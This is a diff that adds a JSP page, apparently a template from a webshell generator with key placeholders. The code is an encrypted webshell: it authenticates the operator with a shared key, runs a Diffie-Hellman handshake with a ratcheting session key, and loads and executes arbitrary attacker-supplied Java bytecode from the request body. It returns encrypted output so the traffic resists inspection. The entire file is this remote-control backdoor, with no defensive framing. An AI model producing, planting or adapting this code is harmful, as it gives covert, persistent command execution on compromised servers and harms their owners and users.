@@ -1,0 +1,156 @@
+<%@ page contentType="text/plain; charset=utf-8" language="java" %>
+<%@ page import="java.math.BigInteger,java.security.*,java.io.*,java.util.*,javax.crypto.*,javax.crypto.spec.*" %>
+<%!
+// MAGIC_XOR: hash ratchet + one-time DH re-root. Only DH public values go on the wire.
+// Java 6 基线：Base64 自实现，不依赖 java.util.Base64。
+{{JVM_CRYPTO1}}
+static byte[] UA(String s)throws Exception{return s.getBytes("UTF-8");}
+static String S8(byte[] b)throws Exception{return new String(b,"UTF-8");}
+static final byte[] KEY = B64D("{{MAGICXOR_KEY_B64}}");
+static final BigInteger P = new BigInteger(1, B64D("{{MAGICXOR_PRIME_DEC}}"));
+static final int MAX = 16;
+static byte[] K;
+static int U;
+static final Object LK = new Object();
+
+static byte[] RB(int n){byte[] b=new byte[n];new SecureRandom().nextBytes(b);return b;}
+static byte[] CB(byte[]... a){int t=0;for(byte[] x:a)t+=x.length;byte[] r=new byte[t];int o=0;for(byte[] x:a){System.arraycopy(x,0,r,o,x.length);o+=x.length;}return r;}
+static byte[] SA(byte[] d)throws Exception{return MessageDigest.getInstance("SHA-256").digest(d);}
+static byte[] HM(byte[] k,byte[] d)throws Exception{Mac m=Mac.getInstance("HmacSHA256");m.init(new SecretKeySpec(k,"HmacSHA256"));return m.doFinal(d);}
+static byte[] TAG(byte[] k,String l,byte[] a,byte[] b)throws Exception{return Arrays.copyOf(HM(k,CB(AS(l),a,b)),4);}
+static boolean EQ(byte[] a,byte[] b){return MessageDigest.isEqual(a,b);}
+static byte[] AS(String s)throws Exception{return s.getBytes("US-ASCII");}
+static byte[] KS(byte[] k,byte[] r,byte[] d)throws Exception{
+  byte[] o=new byte[d.length], p=new byte[r.length+4];
+  System.arraycopy(r,0,p,0,r.length);
+  for(int i=0;i<d.length;i+=32){
+    int c=i/32;
+    p[r.length]=(byte)(c>>>24); p[r.length+1]=(byte)(c>>>16); p[r.length+2]=(byte)(c>>>8); p[r.length+3]=(byte)c;
+    byte[] s=HM(k,p);
+    for(int j=0;j<32&&i+j<d.length;j++) o[i+j]=(byte)(d[i+j]^s[j]);
+  }
+  return o;
+}
+static byte[] ENC(byte[] k)throws Exception{return SA(CB(k,AS("e")));}
+static byte[] MAC(byte[] k)throws Exception{return SA(CB(k,AS("m")));}
+static byte[] SP(byte[] k)throws Exception{return HM(k,AS("s"));}
+static byte[] RT(byte[] z,byte[] key,byte[] c,byte[] s,byte[] r,byte[] r2)throws Exception{return SA(CB(z,key,c,s,r,r2,AS("r")));}
+static byte[] MX(byte[] b,byte[] root)throws Exception{return HM(CB(HM(b,AS("x")),HM(root,AS("x"))),AS("y"));}
+static byte[] FB(BigInteger v){
+  byte[] raw=v.toByteArray(); int off=0;
+  if(raw.length>1&&raw[0]==0)off=1;
+  int len=raw.length-off;
+  if(len>256){off+=len-256;len=256;}
+  byte[] out=new byte[256];
+  System.arraycopy(raw,off,out,256-len,len);
+  return out;
+}
+static byte[] BD(byte[] k,String l,byte[] d)throws Exception{
+  byte[] r=RB(16), ct=KS(ENC(k),r,d);
+  return CB(r,ct,TAG(MAC(k),l,r,ct));
+}
+static byte[] OP(byte[] f,byte[] k,String l)throws Exception{
+  if(f.length<20)return null;
+  byte[] r=Arrays.copyOfRange(f,0,16);
+  byte[] ct=Arrays.copyOfRange(f,16,f.length-4);
+  byte[] tag=Arrays.copyOfRange(f,f.length-4,f.length);
+  if(!EQ(tag,TAG(MAC(k),l,r,ct)))return null;
+  return KS(ENC(k),r,ct);
+}
+
+static class L2 extends ClassLoader{L2(ClassLoader c){super(c);}Class<?> apply(byte[] b){return defineClass(b,0,b.length);}}
+static Object run(byte[] p)throws Exception{
+int l=((p[0]&255)<<24)|((p[1]&255)<<16)|((p[2]&255)<<8)|(p[3]&255);
+byte[] k=java.util.Arrays.copyOfRange(p,4,4+l);
+int o=4+l,n=((p[o]&255)<<8)|(p[o+1]&255);o+=2;
+String[] a=new String[n];
+for(int i=0;i<n;i++){int z=((p[o]&255)<<24)|((p[o+1]&255)<<16)|((p[o+2]&255)<<8)|(p[o+3]&255);o+=4;a[i]=new String(p,o,z,"UTF-8");o+=z;}
+return ((java.util.concurrent.Callable<?>)new L2(Thread.currentThread().getContextClassLoader()).apply(k).getConstructors()[0].newInstance((Object)a)).call();
+}
+%>
+<%
+  try{
+    ByteArrayOutputStream baos=new ByteArrayOutputStream();
+    InputStream is=request.getInputStream();
+    byte[] buf=new byte[4096];int rd;
+    while((rd=is.read(buf))>0)baos.write(buf,0,rd);
+    byte[] frame;
+    try{frame=B64D(S8(baos.toByteArray()).trim());}
+    catch(Throwable t){response.setStatus(400);return;}
+    if(frame.length<20){response.setStatus(400);return;}
+
+    synchronized(LK){
+      // Handshake: R(16) || C(256) || T(4)
+      if(frame.length==276){
+        byte[] r=Arrays.copyOfRange(frame,0,16);
+        byte[] c=Arrays.copyOfRange(frame,16,272);
+        byte[] tag=Arrays.copyOfRange(frame,272,276);
+        if(EQ(tag,TAG(KEY,"h0",r,c))){
+          BigInteger cd=new BigInteger(1,c);
+          if(cd.compareTo(BigInteger.ONE)<=0||cd.compareTo(P.subtract(BigInteger.ONE))>=0){response.setStatus(400);return;}
+          BigInteger y=new BigInteger(1,RB(32));
+          if(y.compareTo(BigInteger.valueOf(2))<0)y=BigInteger.valueOf(2);
+          byte[] s=FB(BigInteger.valueOf(2).modPow(y,P));
+          byte[] z=FB(cd.modPow(y,P));
+          byte[] r2=RB(16);
+          byte[] knew=MX(KEY,RT(z,KEY,c,s,r,r2));
+          if(K!=null)Arrays.fill(K,(byte)0);
+          K=knew; U=0;
+          out.write(B64E(CB(r2,s,TAG(KEY,"h1",r2,s))));
+          out.flush();
+          return;
+        }
+      }
+
+      // Piggyback re-root trial: handshake(276) || command in one request.
+      // Only taken when the first 276 bytes verify as a handshake; a plain
+      // large command frame falls through to the normal path below.
+      if(frame.length>=296){
+        byte[] hr=Arrays.copyOfRange(frame,0,16);
+        byte[] hc=Arrays.copyOfRange(frame,16,272);
+        byte[] htag=Arrays.copyOfRange(frame,272,276);
+        if(EQ(htag,TAG(KEY,"h0",hr,hc))){
+          BigInteger cd=new BigInteger(1,hc);
+          if(cd.compareTo(BigInteger.ONE)<=0||cd.compareTo(P.subtract(BigInteger.ONE))>=0){response.setStatus(400);return;}
+          if(K==null){response.setStatus(440);return;}
+          byte[] cf=Arrays.copyOfRange(frame,276,frame.length);
+          byte[] plain=OP(cf,K,"c");
+          if(plain==null){response.setStatus(400);return;}
+          String output;
+          try{Object result=run(plain);output=(result==null)?"":String.valueOf(result);}catch(Throwable ex){output="ERROR:"+String.valueOf(ex);}
+          byte[] resp=BD(K,"p",UA(output));
+          BigInteger y=new BigInteger(1,RB(32));
+          if(y.compareTo(BigInteger.valueOf(2))<0)y=BigInteger.valueOf(2);
+          byte[] s=FB(BigInteger.valueOf(2).modPow(y,P));
+          byte[] z=FB(cd.modPow(y,P));
+          byte[] r2=RB(16);
+          byte[] knew=MX(K,RT(z,KEY,hc,s,hr,r2));
+          Arrays.fill(K,(byte)0);
+          K=knew; U=0;
+          out.write(B64E(CB(CB(r2,s,TAG(KEY,"h1",r2,s)),resp)));
+          out.flush();
+          return;
+        }
+      }
+
+      if(K==null){response.setStatus(440);return;}
+      if(U>=MAX){response.setStatus(440);return;}
+      byte[] plain=OP(frame,K,"c");
+      if(plain==null){response.setStatus(400);return;}
+      String output;
+      try{
+        Object result=run(plain);
+        output=(result==null)?"":String.valueOf(result);
+      }catch(Throwable ex){output="ERROR:"+String.valueOf(ex);}
+      byte[] resp=BD(K,"p",UA(output));
+      byte[] next=SP(K);
+      Arrays.fill(K,(byte)0);
+      K=next; U++;
+      out.write(B64E(resp));
+      out.flush();
+      return;
+    }
+  }catch(Throwable _e){
+    if(!response.isCommitted())response.setStatus(500);
+  }
+%>
